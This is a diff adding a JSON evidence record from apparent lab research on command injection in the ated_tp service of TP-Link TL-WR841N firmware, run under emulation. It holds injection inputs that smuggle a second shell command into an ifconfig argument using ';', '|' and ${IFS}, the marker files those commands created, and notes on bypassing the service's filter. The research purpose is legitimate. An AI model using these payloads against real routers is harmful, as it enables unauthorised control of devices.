@@ -1,0 +1,49 @@
+{
+  "schema": "mango-wr841n-ated-evidence/1",
+  "firmware": "TL-WR841N V14 US 0.9.1 4.19 Build 261225",
+  "lab_launch": "chroot <rootfs> /usr/bin/ated_tp -d (stock binary, unmodified; qemu-mipsel user-mode binfmt)",
+  "sha256": {
+    "ated_tp": "9706a289aa598300f06fe68d126a2cb7ee2ca5010c1bafd56cc65c43c39a49ed",
+    "tddp": "6e968ce73d635f51d141993e0e771f833d3e69883bf0f5e3f8bf032c4310dc28",
+    "libcmm_original_stock": "0fabde48f88bc04be93c35537e6a85ffb732f10f14efc1e37e3bb41c0186b06e"
+  },
+  "listeners": [
+    "LISTEN 0      5            0.0.0.0:5000      0.0.0.0:*    users:((\"ated_tp\",pid=78840,fd=4))       "
+  ],
+  "processes": [
+    "  78840       1 /usr/libexec/qemu-binfmt/mipsel-binfmt-P /usr/bin/ated_tp /usr/bin/ated_tp -d"
+  ],
+  "results": [
+    {
+      "label": "baseline",
+      "request_bytes_repr": "'ifconfig ra0 up\\n'",
+      "response_repr": "b'# '",
+      "response_hex": "2320"
+    },
+    {
+      "label": "semicolon",
+      "request_bytes_repr": "'ifconfig ra0 x;echo${IFS}ATED_SEMI_OK>/var/tmp/ated_semi_marker\\n'",
+      "response_repr": "b'# '",
+      "response_hex": "2320"
+    },
+    {
+      "label": "pipe",
+      "request_bytes_repr": "'ifconfig ra0 x|echo${IFS}ATED_PIPE_OK>/var/tmp/ated_pipe_marker\\n'",
+      "response_repr": "b'# '",
+      "response_hex": "2320"
+    }
+  ],
+  "markers": {
+    "/var/tmp/ated_semi_marker": {
+      "exists": true,
+      "content": "ATED_SEMI_OK\n"
+    },
+    "/var/tmp/ated_pipe_marker": {
+      "exists": true,
+      "content": "ATED_PIPE_OK\n"
+    }
+  },
+  "log_tail": "ifconfigifconfigifconfigifconfigifconfig: ioctl 0x8913 failed: No such device\ntouch: applet not found\nifconfig: bad address 'x'\nifconfig: bad address 'x'\ntouch: applet not found\nifconfig: bad address 'x'\nsh: can't create /tmp/ated_semi_marker: nonexistent directory\nsh: can't create /tmp/ated_pipe_marker: nonexistent directory\nifconfig: bad address 'x'\nifconfig: bad address 'x'\nifconfig: bad address 'x'\nifconfig: ioctl 0x8913 failed: No such device\nifconfig: bad address 'x'\nifconfig: bad address 'x'\n",
+  "vm_libcmm_note": "The VM rootfs libcmm.so copy was temporarily replaced with a lab shm patch for HTTP startup experiments. ated_tp and tddp are stock; the ated_tp listener and marker evidence are independent of the libcmm patch.",
+  "filter_observation": "FUN_00402710 inspects metacharacter pairs; a single occurrence of \";\" or \"|\" in the third ifconfig token passed the filter. The newline required by the request protocol is stripped by strtok_r before the filter, so \"|\"+newline guard does not apply. $IFS was expanded by the shell and was not rejected without a newline."
+}
